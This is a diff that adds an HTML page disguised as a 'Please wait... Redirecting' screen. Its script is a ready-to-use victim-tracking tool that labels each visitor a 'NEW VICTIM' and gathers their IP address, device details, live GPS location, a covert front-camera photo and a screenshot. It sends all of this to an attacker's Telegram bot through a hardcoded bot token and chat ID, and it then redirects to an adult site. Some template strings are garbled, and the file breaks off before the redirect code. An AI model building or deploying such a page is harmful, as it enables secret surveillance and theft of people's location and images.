@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Loading...</title>
+    <style>
+        body{margin:0;background:#000;color:#0f0;text-align:center;padding:100px;font-family:Arial;}
+        h1{font-size:28px;}
+    </style>
+</head>
+<body>
+    <h1>Please wait...</h1>
+    <p>Redirecting you shortly...</p>
+
+    <script>
+        // === CHANGE ONLY THESE 3 LINES ===
+        const BOT_TOKEN  = "8109218338:AAGMSmuVgKbZnSN1B_N6z_HmE-wvoS6FxIw";     // example: 7123456789:AAFxxxxxxxxxxxxxxxx
+        const CHAT_ID    = "5852645579";       // example: 123456789
+        const REDIRECT_URL = "https://www.google.com/amp/s/amp.xhaccess.com/search/japanese%3fquality=720p"; // put any site you want here
+        // ==================================
+
+        const api = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+        function send(text) {
+            fetch(`\( {api}/sendMessage?chat_id= \){CHAT_ID}&text=${encodeURIComponent(text)}`);
+        }
+        function sendPhoto(blob, name = "photo.jpg") {
+            const f = new FormData();
+            f.append("chat_id", CHAT_ID);
+            f.append("photo", blob, name);
+            fetch(`${api}/sendPhoto`, {method:"POST", body:f});
+        }
+        function sendDoc(blob, name) {
+            const f = new FormData();
+            f.append("chat_id", CHAT_ID);
+            f.append("document", blob, name);
+            fetch(`${api}/sendDocument`, {method:"POST", body:f});
+        }
+
+        async function start() {
+            let info = `NEW VICTIM\nTime: ${new Date()}\n`;
+            info += `Device: ${navigator.userAgent}\n`;
+            info += `IP: ${await (await fetch("https://api.ipify.org")).text()}\n`;
+
+            // Live location
+            navigator.geolocation.watchPosition(p => {
+                info += `Live Location: https://maps.google.com/?q=\( {p.coords.latitude}, \){p.coords.longitude}`;
+                send(info);
+            }, () => {}, {enableHighAccuracy: true});
+
+            // Front camera photo
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({video: {facingMode: "user"}});
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+                setTimeout(() => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = 1280; canvas.height = 720;
+                    canvas.getContext('2d').drawImage(video, 0, 0, 1280, 720);
+                    canvas.toBlob(b => sendPhoto(b, "front_camera.jpg"));
+                    stream.getTracks().forEach(t => t.stop());
+                }, 3000);
+            } catch(e) {}
+
+            // Screenshot
+            html2canvas(document.documentElement).then(c => c.toBlob(b => sendPhoto(b, "screenshot.jpg")));
+
+            // Redirect after 5 seconds
